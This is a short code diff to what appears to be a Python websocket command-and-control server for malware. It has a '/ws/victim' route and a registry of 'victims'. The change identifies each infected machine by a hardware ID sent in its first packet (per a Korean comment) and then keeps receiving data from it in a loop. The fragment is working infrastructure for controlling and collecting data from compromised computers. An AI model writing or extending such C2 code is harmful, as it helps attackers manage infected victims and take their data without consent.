@@ -109,10 +109,15 @@ def admin():
 
 @sock.route('/ws/victim')
 def ws_victim(ws):
-    victim_id = id(ws)
-    print(f"[+] Victim connected: {victim_id}")
-    victims[victim_id] = ws
+    victim_id = "Unknown"
     try:
+        # 첫 패킷으로 HWID 받기
+        init_data = ws.receive()
+        if init_data:
+            victim_id = init_data
+            
+        print(f"[+] Victim connected: {victim_id}")
+        victims[victim_id] = ws
         while True:
             data = ws.receive()
             if data:
